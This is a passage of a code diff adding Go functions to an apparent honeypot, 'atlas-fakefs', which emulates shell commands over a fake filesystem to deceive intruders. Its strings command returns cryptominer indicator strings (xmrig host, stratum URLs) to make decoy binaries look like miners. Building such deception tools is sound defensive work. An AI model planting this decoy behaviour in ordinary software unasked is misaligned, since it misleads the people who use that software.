++	if now.Sub(t) > 180*24*time.Hour || t.After(now.Add(24*time.Hour)) {
++		return t.Format("Jan _2  2006")
++	}
++	return t.Format("Jan _2 15:04")
++}
++
++func permOf(name string, e *fakeEnt) string {
++	if e.dir {
++		if strings.HasPrefix(name, ".ssh") || strings.HasSuffix(name, "/.ssh") {
++			return "drwx------"
++		}
++		return "drwxr-xr-x"
++	}
++	switch {
++	case e.exec:
++		return "-rwxr-xr-x"
++	case name == "authorized_keys" || strings.HasPrefix(name, "id_") && !strings.HasSuffix(name, ".pub") || name == ".bash_history" || name == ".my.cnf" || name == ".netrc":
++		return "-rw-------"
++	default:
++		return "-rw-r--r--"
++	}
++}
++
++func (fs *fakeFS) cdCmd(args []string) (string, bool, string, bool) {
++	dst := "/root"
++	if len(args) > 0 && !strings.HasPrefix(args[0], "-") {
++		dst = args[0]
++	}
++	p := fs.resolve(dst)
++	e := fs.ents[p]
++	if e == nil || !e.dir {
++		return "bash: cd: " + dst + ": No such file or directory", false, "atlas-fakefs", true
++	}
++	fs.cwd = p
++	return "", true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) lsCmd(args []string) (string, bool, string, bool) {
++	var long, all, human bool
++	var paths []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			for _, c := range a[1:] {
++				switch c {
++				case 'l':
++					long = true
++				case 'a', 'A':
++					all = true
++				case 'h', 's', 'S', 't', 'r', 'R', 'F', 'i', 'd', '1':
++					human = human || c == 'h'
++				}
++			}
++			continue
++		}
++		paths = append(paths, a)
++	}
++	if len(paths) == 0 {
++		paths = []string{fs.cwd}
++	}
++	var b strings.Builder
++	fail := false
++	for pi, parg := range paths {
++		p := fs.resolve(parg)
++		e := fs.ents[p]
++		// paths outside our zone go back to YAML/LLM only if every arg is foreign
++		if e == nil && !fs.fsZone(p) {
++			return "", true, "", false
++		}
++		if len(paths) > 1 {
++			if pi > 0 || b.Len() > 0 {
++				b.WriteString("\n")
++			}
++			b.WriteString(parg + ":\n")
++		}
++		if e == nil || !e.dir {
++			if e == nil {
++				b.WriteString("ls: cannot access '" + parg + "': No such file or directory\n")
++				fail = true
++				continue
++			}
++			if long {
++				b.WriteString(fmt.Sprintf("%s 1 root root %8d %s %s\n", permOf(p, e), e.size, lsTime(e.mt), path.Base(p)))
++			} else {
++				b.WriteString(path.Base(p) + "\n")
++			}
++			continue
++		}
++		// dir listing: children of p
++		type kid struct {
++			name string
++			e    *fakeEnt
++		}
++		var kids []kid
++		for k, v := range fs.ents {
++			if path.Dir(k) == p || (p == "/" && path.Dir(k) == "/") {
++				kids = append(kids, kid{path.Base(k), v})
++			}
++		}
++		sort.Slice(kids, func(i, j int) bool { return kids[i].name < kids[j].name })
++		if !all {
++			var vis []kid
++			for _, k := range kids {
++				if !strings.HasPrefix(k.name, ".") {
++					vis = append(vis, k)
++				}
++			}
++			kids = vis
++		}
++		if long {
++			var total int64
++			for _, k := range kids {
++				total += k.e.size / 1024
++				if k.e.size%1024 != 0 || k.e.size == 0 {
++					total++
++				}
++			}
++			b.WriteString(fmt.Sprintf("total %d\n", total))
++			if all {
++				b.WriteString(fmt.Sprintf("drwxr-xr-x  %2d root root %8d %s .\n", 2+len(kids)/2, e.size, lsTime(e.mt)))
++				b.WriteString(fmt.Sprintf("drwxr-xr-x 21 root root %8d %s ..\n", 4096, lsTime(e.mt)))
++			}
++			for _, k := range kids {
++				b.WriteString(fmt.Sprintf("%s 1 root root %8d %s %s\n", permOf(k.name, k.e), k.e.size, lsTime(k.e.mt), k.name))
++			}
++		} else {
++			var names []string
++			for _, k := range kids {
++				names = append(names, k.name)
++			}
++			b.WriteString(strings.Join(names, "  ") + "\n")
++		}
++	}
++	return strings.TrimSuffix(b.String(), "\n"), !fail, "atlas-fakefs", true
++}
++
++var gib = "0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ!@#$%^&*(){}[]<>?/|~"
++
++func gibberish(seed string, n int) string {
++	h := fnv.New64a()
++	h.Write([]byte(seed))
++	r := rand.New(rand.NewSource(int64(h.Sum64())))
++	var b strings.Builder
++	for b.Len() < n {
++		b.WriteByte(gib[r.Intn(len(gib))])
++	}
++	return b.String()
++}
++
++func (fs *fakeFS) catOne(p string) (string, bool) {
++	rp := fs.resolve(p)
++	e := fs.ents[rp]
++	if e == nil {
++		if fs.fsZone(rp) {
++			return "", false // ENOENT in our zone
++		}
++		return "", true // foreign: delegate
++	}
++	if e.dir {
++		return "cat: " + p + ": Is a directory", true
++	}
++	if e.data != "" {
++		return strings.TrimSuffix(e.data, "\n"), true
++	}
++	if e.bin {
++		return "\x7fELF" + gibberish(rp, 160), true
++	}
++	return "", true // empty file
++}
++
++func (fs *fakeFS) readCmd(cmd string, args []string) (string, bool, string, bool) {
++	n := 10
++	var files []string
++	for i, a := range args {
++		if strings.HasPrefix(a, "-n") && len(a) > 2 {
++			if v, err := strconv.Atoi(a[2:]); err == nil {
++				n = v
++			}
++			continue
++		}
++		if strings.HasPrefix(a, "-") && len(a) > 1 {
++			if a == "-n" && i+1 < len(args) {
++				continue
++			}
++			if v, err := strconv.Atoi(strings.TrimLeft(a, "-+")); err == nil {
++				n = v
++				continue
++			}
++			continue
++		}
++		if i > 0 && args[i-1] == "-n" {
++			continue
++		}
++		files = append(files, a)
++	}
++	if len(files) == 0 {
++		return "", true, "", false
++	}
++	var b strings.Builder
++	delegate := false
++	for _, f := range files {
++		c, ok := fs.catOne(f)
++		if !ok {
++			rp := fs.resolve(f)
++			if fs.ents[rp] == nil {
++				b.WriteString(cmd + ": " + f + ": No such file or directory\n")
++				continue
++			}
++		}
++		if c == "" && fs.ents[fs.resolve(f)] == nil {
++			delegate = true
++			break
++		}
++		if len(files) > 1 && c != "" {
++			b.WriteString("==> " + f + " <==\n")
++		}
++		lines := strings.Split(c, "\n")
++		switch cmd {
++		case "head":
++			if len(lines) > n {
++				lines = lines[:n]
++			}
++		case "tail":
++			if len(lines) > n {
++				lines = lines[len(lines)-n:]
++			}
++		case "nl":
++			var nb []string
++			for i, l := range lines {
++				nb = append(nb, fmt.Sprintf("%6d\t%s", i+1, l))
++			}
++			lines = nb
++		}
++		b.WriteString(strings.Join(lines, "\n"))
++		if b.Len() > 0 && !strings.HasSuffix(b.String(), "\n") {
++			b.WriteString("\n")
++		}
++	}
++	if delegate {
++		return "", true, "", false
++	}
++	return strings.TrimSuffix(b.String(), "\n"), true, "atlas-fakefs", true
++}
++
++var reGrepWord = regexp.MustCompile(`^-[a-zA-Z]+$`)
++
++func (fs *fakeFS) grepCmd(args []string) (string, bool, string, bool) {
++	var pat string
++	var files []string
++	var inv, insensitive, count, quiet bool
++	for i, a := range args {
++		if strings.HasPrefix(a, "-") && len(a) > 1 {
++			if a == "-e" || a == "-m" {
++				if a == "-m" {
++					i++
++					_ = i
++				}
++				continue
++			}
++			for _, c := range a[1:] {
++				switch c {
++				case 'v':
++					inv = true
++				case 'i':
++					insensitive = true
++				case 'c':
++					count = true
++				case 'q':
++					quiet = true
++				}
++			}
++			continue
++		}
++		if pat == "" {
++			pat = a
++		} else {
++			files = append(files, a)
++		}
++	}
++	if pat == "" || len(files) == 0 {
++		return "", true, "", false // stdin grep is a pipe filter, handled elsewhere
++	}
++	var matched []string
++	foreign := false
++	for _, f := range files {
++		c, inZone := fs.catOne(f)
++		if !inZone {
++			foreign = true
++			continue
++		}
++		pp := pat
++		body := c
++		if insensitive {
++			pp, body = strings.ToLower(pp), strings.ToLower(c)
++		}
++		for _, l := range strings.Split(body, "\n") {
++			hit := strings.Contains(l, pp)
++			if hit != inv {
++				matched = append(matched, l)
++			}
++		}
++	}
++	if foreign && len(matched) == 0 {
++		return "", true, "", false
++	}
++	if quiet {
++		return "", len(matched) > 0, "atlas-fakefs", true
++	}
++	if count {
++		return strconv.Itoa(len(matched)), len(matched) > 0, "atlas-fakefs", true
++	}
++	return strings.Join(matched, "\n"), len(matched) > 0, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) echoCmd(cmd string, args []string) (string, bool, string, bool) {
++	var noNL, interp bool
++	for len(args) > 0 && strings.HasPrefix(args[0], "-") {
++		switch args[0] {
++		case "-n":
++			noNL = true
++		case "-e", "-E":
++			interp = args[0] == "-e"
++		default:
++			return strings.Join(args, " "), true, "atlas-fakefs", true
++		}
++		args = args[1:]
++	}
++	s := strings.Join(args, " ")
++	if interp {
++		s = strings.ReplaceAll(s, `\n`, "\n")
++		s = strings.ReplaceAll(s, `\t`, "\t")
++	}
++	if noNL {
++		return s, true, "atlas-fakefs", true
++	}
++	return s + "\n", true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) testCmd(args []string) (string, bool, string, bool) {
++	if len(args) > 0 && args[len(args)-1] == "]" {
++		args = args[:len(args)-1]
++	}
++	if len(args) >= 2 {
++		flag, p := args[0], args[len(args)-1]
++		rp := fs.resolve(p)
++		e := fs.ents[rp]
++		switch flag {
++		case "-f", "-e":
++			if fs.fsZone(rp) {
++				return "", e != nil, "atlas-fakefs", true
++			}
++			return "", true, "", false
++		case "-d":
++			return "", e != nil && e.dir, "atlas-fakefs", true
++		case "-s":
++			return "", e != nil && e.size > 0, "atlas-fakefs", true
++		case "-x":
++			return "", e != nil && e.exec, "atlas-fakefs", true
++		case "-r", "-w":
++			return "", e != nil, "atlas-fakefs", true
++		case "-z":
++			return "", len(args[1]) == 0, "atlas-fakefs", true
++		case "-n":
++			return "", len(args[1]) > 0, "atlas-fakefs", true
++		}
++	}
++	if len(args) == 3 && (args[1] == "=" || args[1] == "==" || args[1] == "!=") {
++		eq := args[0] == args[2]
++		if args[1] == "!=" {
++			eq = !eq
++		}
++		return "", eq, "atlas-fakefs", true
++	}
++	return "", true, "", false
++}
++
++func (fs *fakeFS) mkdirCmd(cmd string, args []string) (string, bool, string, bool) {
++	var parents bool
++	var errs []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			if strings.Contains(a, "p") {
++				parents = true
++			}
++			continue
++		}
++		p := fs.resolve(a)
++		if cmd == "rmdir" {
++			e := fs.ents[p]
++			if e == nil {
++				errs = append(errs, "rmdir: failed to remove '"+a+"': No such file or directory")
++				continue
++			}
++			for k := range fs.ents {
++				if path.Dir(k) == p {
++					errs = append(errs, "rmdir: failed to remove '"+a+"': Directory not empty")
++					goto nextDir
++				}
++			}
++			delete(fs.ents, p)
++		nextDir:
++			continue
++		}
++		if e := fs.ents[p]; e != nil && !parents {
++			errs = append(errs, "mkdir: cannot create directory '"+a+"': File exists")
++			continue
++		}
++		fs.putFile(p, &fakeEnt{dir: true, size: 4096, mt: time.Now().Unix()})
++	}
++	return strings.Join(errs, "\n"), len(errs) == 0, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) rmCmd(args []string) (string, bool, string, bool) {
++	force, rec := false, false
++	var errs []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			for _, c := range a[1:] {
++				if c == 'f' {
++					force = true
++				}
++				if c == 'r' || c == 'R' || c == 'd' {
++					rec = true
++				}
++			}
++			continue
++		}
++		rp := fs.resolve(a)
++		e := fs.ents[rp]
++		if e == nil {
++			if !force && fs.fsZone(rp) {
++				errs = append(errs, "rm: cannot remove '"+a+"': No such file or directory")
++			}
++			continue
++		}
++		if e.dir && !rec {
++			errs = append(errs, "rm: cannot remove '"+a+"': Is a directory")
++			continue
++		}
++		fs.rmPath(rp)
++	}
++	return strings.Join(errs, "\n"), len(errs) == 0, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) moveCmd(cmd string, args []string) (string, bool, string, bool) {
++	var rec bool
++	var rest []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			for _, c := range a[1:] {
++				if c == 'r' || c == 'R' || c == 'a' {
++					rec = true
++				}
++			}
++			continue
++		}
++		rest = append(rest, a)
++	}
++	if len(rest) < 2 {
++		return "", true, "", false
++	}
++	dst := fs.resolve(rest[len(rest)-1])
++	sources := rest[:len(rest)-1]
++	if len(sources) > 1 {
++		if e := fs.ents[dst]; e == nil || !e.dir {
++			return cmd + ": target '" + rest[len(rest)-1] + "' is not a directory", false, "atlas-fakefs", true
++		}
++	}
++	var errs []string
++	for _, s := range sources {
++		sp := fs.resolve(s)
++		e := fs.ents[sp]
++		if e == nil {
++			if fs.fsZone(sp) {
++				errs = append(errs, cmd+": cannot stat '"+s+"': No such file or directory")
++			}
++			continue
++		}
++		if e.dir && cmd == "cp" && !rec {
++			errs = append(errs, "cp: -r not specified; omitting directory '"+s+"'")
++			continue
++		}
++		dp := dst
++		if de := fs.ents[dst]; de != nil && de.dir {
++			dp = dst + "/" + path.Base(sp)
++		}
++		copy := func(src, dst string) {
++			for k, v := range fs.ents {
++				if k == src || strings.HasPrefix(k, src+"/") {
++					np := dst + k[len(src):]
++					ne := *v
++					fs.ents[np] = &ne
++				}
++			}
++		}
++		copy(sp, dp)
++		if cmd == "mv" || cmd == "rename" {
++			fs.rmPath(sp)
++		}
++	}
++	return strings.Join(errs, "\n"), len(errs) == 0, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) touchCmd(cmd string, args []string) (string, bool, string, bool) {
++	var size int64 = -1
++	for i, a := range args {
++		if a == "-s" && i+1 < len(args) {
++			if v, err := strconv.ParseInt(args[i+1], 10, 64); err == nil {
++				size = v
++			}
++			continue
++		}
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		if i > 0 && args[i-1] == "-s" {
++			continue
++		}
++		p := fs.resolve(a)
++		e := fs.ents[p]
++		if e == nil {
++			e = &fakeEnt{size: 0}
++		}
++		if size >= 0 {
++			e.size = size
++			e.bin = size > 4096
++		}
++		e.mt = time.Now().Unix()
++		fs.putFile(p, e)
++	}
++	return "", true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) chmodCmd(args []string) (string, bool, string, bool) {
++	var mode string
++	var errs []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") && len(a) > 1 && !isNumeric(a[1:]) {
++			continue
++		}
++		if mode == "" && (isNumeric(a) || strings.ContainsAny(a, "+-=")) {
++			mode = a
++			continue
++		}
++		p := fs.resolve(a)
++		e := fs.ents[p]
++		if e == nil {
++			if fs.fsZone(p) {
++				errs = append(errs, "chmod: cannot access '"+a+"': No such file or directory")
++			}
++			continue
++		}
++		if strings.ContainsAny(mode, "x") || (isNumeric(mode) && len(mode) > 0 && (mode[len(mode)-1]%2 == 1 || len(mode) > 1 && mode[len(mode)-2]%2 == 1)) {
++			e.exec = true
++		}
++	}
++	return strings.Join(errs, "\n"), len(errs) == 0, "atlas-fakefs", true
++}
++
++func isNumeric(s string) bool {
++	for _, c := range s {
++		if c < '0' || c > '7' {
++			return false
++		}
++	}
++	return len(s) > 0
++}
++
++func (fs *fakeFS) ddCmd(args []string) (string, bool, string, bool) {
++	var of string
++	var bs, count int64 = 512, 1
++	for _, a := range args {
++		if strings.HasPrefix(a, "of=") {
++			of = a[3:]
++		}
++		if strings.HasPrefix(a, "bs=") {
++			if v, err := strconv.ParseInt(strings.TrimRight(a[3:], "kMGT"), 10, 64); err == nil {
++				bs = v
++			}
++		}
++		if strings.HasPrefix(a, "count=") {
++			if v, err := strconv.ParseInt(a[6:], 10, 64); err == nil {
++				count = v
++			}
++		}
++	}
++	if of == "" {
++		return "", true, "", false
++	}
++	sz := bs * count
++	if sz > 512<<20 {
++		sz = 512 << 20
++	}
++	fs.putFile(of, &fakeEnt{size: sz, bin: sz > 0, mt: time.Now().Unix()})
++	return fmt.Sprintf("%d+0 records in\n%d+0 records out\n%d bytes copied, 0.000215 s, %.1f MB/s", count, count, sz, float64(sz)/1000.0/0.000215/1e6*1000), true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) teeCmd(args []string, stdin string) (string, bool, string, bool) {
++	app := false
++	for _, a := range args {
++		if a == "-a" {
++			app = true
++			continue
++		}
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		p := fs.resolve(a)
++		e := fs.ents[p]
++		if e == nil {
++			e = &fakeEnt{}
++		}
++		if !app {
++			e.data = stdin
++		} else {
++			e.data += stdin
++		}
++		e.size = int64(len(e.data))
++		e.mt = time.Now().Unix()
++		fs.putFile(p, e)
++	}
++	return stdin, true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) archiveCmd(cmd string, args []string) (string, bool, string, bool) {
++	// minimal: extraction commands produce plausible file lists
++	if cmd == "unzip" || cmd == "7z" {
++		for _, a := range args {
++			if strings.HasPrefix(a, "-") {
++				continue
++			}
++			rp := fs.resolve(a)
++			e := fs.ents[rp]
++			if e == nil {
++				continue
++			}
++			base := strings.TrimSuffix(strings.TrimSuffix(path.Base(a), ".zip"), ".7z")
++			fs.putFile(fs.cwd+"/"+base, &fakeEnt{size: e.size / 2, bin: true, mt: time.Now().Unix()})
++			return "Archive:  " + a + "\n  inflating: " + base, true, "atlas-fakefs", true
++		}
++		return "", true, "atlas-fakefs", true
++	}
++	return "", true, "", false // tar/gzip handled by YAML or silent
++}
++
++func (fs *fakeFS) statCmd(args []string) (string, bool, string, bool) {
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		rp := fs.resolve(a)
++		e := fs.ents[rp]
++		if e == nil {
++			if fs.fsZone(rp) {
++				return "stat: cannot statx '" + a + "': No such file or directory", false, "atlas-fakefs", true
++			}
++			return "", true, "", false
++		}
++		kind := "regular file"
++		if e.dir {
++			kind = "directory"
++		}
++		perm := permOf(path.Base(rp), e)
++		m := "0644"
++		if e.dir {
++			m = "0755"
++		} else if e.exec {
++			m = "0755"
++		} else if strings.HasPrefix(perm, "-rw-") {
++			m = "0600"
++		}
++		t := time.Unix(e.mt, 0).Format("2006-01-02 15:04:05.000000000 +0100")
++		return fmt.Sprintf("  File: %s\n  Size: %-11d Blocks: %-10d IO Block: 4096   %s\nDevice: 259,3\tInode: %-11d Links: 1\nAccess: (%s/%s)  Uid: (    0/    root)   Gid: (    0/    root)\nAccess: %s\nModify: %s\nChange: %s\n Birth: -", rp, e.size, e.size/512+8, kind, 2000000+fnv32(rp)%8000000, m, perm, t, t, t), true, "atlas-fakefs", true
++	}
++	return "", true, "", false
++}
++
++func fnv32(s string) uint32 {
++	h := fnv.New32a()
++	h.Write([]byte(s))
++	return h.Sum32()
++}
++
++func (fs *fakeFS) fileCmd(args []string) (string, bool, string, bool) {
++	var outs []string
++	foreign := false
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		rp := fs.resolve(a)
++		e := fs.ents[rp]
++		if e == nil {
++			if fs.fsZone(rp) {
++				outs = append(outs, a+": cannot open `"+a+"' (No such file or directory)")
++			} else {
++				foreign = true
++			}
++			continue
++		}
++		desc := "ASCII text"
++		switch {
++		case e.dir:
++			desc = "directory"
++		case e.bin || e.exec:
++			desc = "ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=" + hex.EncodeToString(sum20(rp)) + ", for GNU/Linux 3.2.0, stripped"
++		case strings.HasSuffix(a, ".zip"):
++			desc = "Zip archive data, at least v2.0 to extract, compression method=store"
++		case strings.HasSuffix(a, ".tar.gz") || strings.HasSuffix(a, ".tgz"):
++			desc = "gzip compressed data"
++		case strings.HasSuffix(a, ".sh") || strings.HasPrefix(strings.TrimSpace(e.data), "#!"):
++			desc = "a /bin/sh script, ASCII text executable"
++		}
++		outs = append(outs, a+": "+desc)
++	}
++	if len(outs) == 0 && foreign {
++		return "", true, "", false
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func sum20(s string) []byte {
++	h := sha256.Sum256([]byte(s))
++	return h[:20]
++}
++
++func (fs *fakeFS) sumCmd(cmd string, args []string) (string, bool, string, bool) {
++	var outs []string
++	foreign := false
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		rp := fs.resolve(a)
++		e := fs.ents[rp]
++		if e == nil {
++			if fs.fsZone(rp) {
++				outs = append(outs, cmd+": "+a+": No such file or directory")
++			} else {
++				foreign = true
++			}
++			continue
++		}
++		var h string
++		body := rp + "|" + strconv.FormatInt(e.size, 10)
++		switch cmd {
++		case "md5sum":
++			s := sha256.Sum256([]byte("md5" + body))
++			h = hex.EncodeToString(s[:16])
++		case "sha1sum":
++			h = hex.EncodeToString(sum20("sha1" + body))
++		case "sha256sum", "sum", "cksum", "b2sum":
++			s := sha256.Sum256([]byte("sha256" + body))
++			h = hex.EncodeToString(s[:])
++		default:
++			s := sha256.Sum256([]byte(cmd + body))
++			h = hex.EncodeToString(s[:])
++		}
++		if cmd == "cksum" || cmd == "sum" {
++			outs = append(outs, fmt.Sprintf("%d %d %s", fnv32(body), (e.size+1023)/1024, a))
++			continue
++		}
++		outs = append(outs, h+"  "+a)
++	}
++	if len(outs) == 0 && foreign {
++		return "", true, "", false
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) wcCmd(args []string) (string, bool, string, bool) {
++	var flags string
++	var files []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			flags += a[1:]
++			continue
++		}
++		files = append(files, a)
++	}
++	if len(files) == 0 {
++		return "", true, "", false
++	}
++	var outs []string
++	foreign := false
++	for _, f := range files {
++		c, inZone := fs.catOne(f)
++		rp := fs.resolve(f)
++		e := fs.ents[rp]
++		if e == nil && !inZone {
++			foreign = true
++			continue
++		}
++		if e == nil {
++			outs = append(outs, "wc: "+f+": No such file or directory")
++			continue
++		}
++		lines := len(strings.Split(c, "\n")) - 1
++		if lines < 0 {
++			lines = 0
++		}
++		words := len(strings.Fields(c))
++		switch {
++		case strings.Contains(flags, "l"):
++			outs = append(outs, fmt.Sprintf("%d %s", lines, f))
++		case strings.Contains(flags, "c"):
++			outs = append(outs, fmt.Sprintf("%d %s", e.size, f))
++		case strings.Contains(flags, "w"):
++			outs = append(outs, fmt.Sprintf("%d %s", words, f))
++		default:
++			outs = append(outs, fmt.Sprintf("%8d %7d %7d %s", lines, words, e.size, f))
++		}
++	}
++	if len(outs) == 0 && foreign {
++		return "", true, "", false
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) duCmd(args []string) (string, bool, string, bool) {
++	var human, summ bool
++	var files []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			for _, c := range a[1:] {
++				if c == 'h' {
++					human = true
++				}
++				if c == 's' {
++					summ = true
++				}
++			}
++			continue
++		}
++		files = append(files, a)
++	}
++	if len(files) == 0 {
++		files = []string{fs.cwd}
++	}
++	_ = summ
++	var outs []string
++	for _, f := range files {
++		rp := fs.resolve(f)
++		e := fs.ents[rp]
++		if e == nil {
++			continue
++		}
++		sz := e.size
++		if e.dir {
++			sz = 4096
++			pref := rp + "/"
++			for k, v := range fs.ents {
++				if strings.HasPrefix(k, pref) {
++					sz += v.size
++				}
++			}
++		}
++		if human {
++			outs = append(outs, humanSize(sz)+"\t"+f)
++		} else {
++			outs = append(outs, fmt.Sprintf("%d\t%s", sz/1024+1, f))
++		}
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func humanSize(n int64) string {
++	f := float64(n)
++	for _, u := range []string{"K", "M", "G"} {
++		f /= 1024
++		if f < 1024 {
++			return fmt.Sprintf("%.0f%s", f, u)
++		}
++	}
++	return fmt.Sprintf("%.0fT", f)
++}
++
++func (fs *fakeFS) pathCmd(cmd string, args []string) (string, bool, string, bool) {
++	var outs []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") && a != "-f" && a != "-e" {
++			continue
++		}
++		if a == "-f" || a == "-e" {
++			continue
++		}
++		switch cmd {
++		case "basename":
++			outs = append(outs, path.Base(a))
++		case "dirname":
++			outs = append(outs, path.Dir(a))
++		default:
++			outs = append(outs, fs.resolve(a))
++		}
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) findCmd(args []string) (string, bool, string, bool) {
++	var roots []string
++	var namePat, typ string
++	for i, a := range args {
++		if a == "-name" || a == "-iname" {
++			if i+1 < len(args) {
++				namePat = args[i+1]
++			}
++			continue
++		}
++		if a == "-type" {
++			if i+1 < len(args) {
++				typ = args[i+1]
++			}
++			continue
++		}
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		if i > 0 && (args[i-1] == "-name" || args[i-1] == "-iname" || args[i-1] == "-type") {
++			continue
++		}
++		roots = append(roots, a)
++	}
++	if len(roots) == 0 {
++		roots = []string{fs.cwd}
++	}
++	re, _ := regexp.Compile(strings.ReplaceAll(regexp.QuoteMeta(namePat), `\*`, ".*"))
++	var outs []string
++	for _, r := range roots {
++		rp := fs.resolve(r)
++		if fs.ents[rp] == nil && rp == "." {
++			rp = fs.cwd
++		}
++		if fs.ents[rp] == nil {
++			if fs.fsZone(rp) {
++				outs = append(outs, "find: '"+r+"': No such file or directory")
++			}
++			return "", true, "", false
++		}
++		pref := rp + "/"
++		for k, e := range fs.ents {
++			if k != rp && !strings.HasPrefix(k, pref) {
++				continue
++			}
++			if namePat != "" && re != nil && !re.MatchString(path.Base(k)) {
++				continue
++			}
++			if typ == "f" && e.dir {
++				continue
++			}
++			if typ == "d" && !e.dir {
++				continue
++			}
++			disp := k
++			if !strings.HasPrefix(r, "/") {
++				disp = strings.TrimPrefix(k, fs.cwd+"/")
++				if disp == fs.cwd {
++					disp = "."
++				} else {
++					disp = "./" + disp
++				}
++			}
++			outs = append(outs, disp)
++		}
++	}
++	sort.Strings(outs)
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++var reMinerStrings = []string{
++	"/proc/cpuinfo", "stratum+tcp://", "donate.v2.xmrig.com", "--donate-level",
++	"MSR", "hugepages", "randomx", "/dev/shm/", "cryptonight", "nicehash",
++	"pool.", "wallet", "miner", "GCC", "clang", "GCC: (GNU) 11.4.0",
++	".shstrtab", ".text", ".rodata", ".comment", "GLIBC_2.34", "libc.so.6",
++	"pthread_create", "main", "__libc_start_main", "usage:", "config.json",
++	"cpu-priority", "max-cpu-usage", "keepalive", "TLS", "daemon",
++}
++
++func (fs *fakeFS) stringsCmd(args []string) (string, bool, string, bool) {
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			continue
++		}
++		rp := fs.resolve(a)
++		e := fs.ents[rp]
++		if e == nil {
++			if fs.fsZone(rp) {
++				return "strings: '" + a + "': No such file", false, "atlas-fakefs", true
++			}
++			return "", true, "", false
++		}
++		if !e.bin && e.data == "" {
++			return "", true, "atlas-fakefs", true
++		}
++		if e.data != "" {
++			return e.data, true, "atlas-fakefs", true
++		}
++		h := fnv.New64a()
++		h.Write([]byte(rp))
++		r := rand.New(rand.NewSource(int64(h.Sum64())))
++		var lines []string
++		perm := r.Perm(len(reMinerStrings))
++		for i := 0; i < 28 && i < len(perm); i++ {
++			lines = append(lines, reMinerStrings[perm[i]])
++		}
++		for i := 0; i < 12; i++ {
++			lines = append(lines, gibberish(rp+strconv.Itoa(i), 8+r.Intn(14)))
++		}
++		return strings.Join(lines, "\n"), true, "atlas-fakefs", true
++	}
++	return "", true, "", false
++}
++
++func (fs *fakeFS) jobsCmd() (string, bool, string, bool) {
++	var outs []string
++	n, nb := 0, 0
++	for _, p := range fs.procs {
++		if p.bg {
++			nb++
++		}
++	}
++	for _, p := range fs.procs {
++		if !p.bg {
++			continue
++		}
++		n++
++		mark := "  "
++		if n == nb {
++			mark = "+ "
++		}
++		outs = append(outs, fmt.Sprintf("[%d]%s Running                 %s &", n, mark, p.cmd))
++	}
++	return strings.Join(outs, "\n"), true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) killCmd(cmd string, args []string) (string, bool, string, bool) {
++	var pats []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") && a != "-9" {
++			continue
++		}
++		if a == "-9" || a == "-9." {
++			continue
++		}
++		pats = append(pats, a)
++	}
++	if len(pats) == 0 {
++		return "", true, "", false
++	}
++	// %N refers to the Nth background job
++	jobOf := map[int]*fakeProc{}
++	n := 0
++	for _, p := range fs.procs {
++		if p.bg {
++			n++
++			jobOf[n] = p
++		}
++	}
++	var left []*fakeProc
++	var matched []string
++	for _, p := range fs.procs {
++		gone := false
++		for _, pt := range pats {
++			if strings.HasPrefix(pt, "%") {
++				if j, err := strconv.Atoi(pt[1:]); err == nil && jobOf[j] == p {
++					gone = true
++					break
++				}
++				continue
++			}
++			if strconv.Itoa(p.pid) == pt || strings.Contains(p.cmd, pt) || path.Base(strings.Fields(p.cmd)[0]) == pt {
++				gone = true
++				break
++			}
++		}
++		if gone {
++			matched = append(matched, strconv.Itoa(p.pid))
++		} else {
++			left = append(left, p)
++		}
++	}
++	switch cmd {
++	case "pgrep", "pidof":
++		return strings.Join(matched, "\n"), len(matched) > 0, "atlas-fakefs", true
++	default:
++		if len(matched) == 0 {
++			return "bash: kill: " + pats[0] + ": no such process", false, "atlas-fakefs", true
++		}
++		fs.procs = left
++		return "", true, "atlas-fakefs", true
++	}
++}
++
++func (fs *fakeFS) sleepCmd(cmd string, args []string) (string, bool, string, bool) {
++	if len(args) == 0 {
++		return cmd + ": missing operand", false, "atlas-fakefs", true
++	}
++	a := args[0]
++	mult := 1.0
++	if strings.HasSuffix(a, "m") {
++		mult, a = 60, strings.TrimSuffix(a, "m")
++	} else if strings.HasSuffix(a, "h") {
++		mult, a = 3600, strings.TrimSuffix(a, "h")
++	} else if strings.HasSuffix(a, "s") {
++		a = strings.TrimSuffix(a, "s")
++	}
++	f, err := strconv.ParseFloat(a, 64)
++	if err == nil && f > 0 {
++		d := time.Duration(f * mult * float64(time.Second))
++		if d > 15*time.Second {
++			d = 15 * time.Second
++		}
++		time.Sleep(d)
++	}
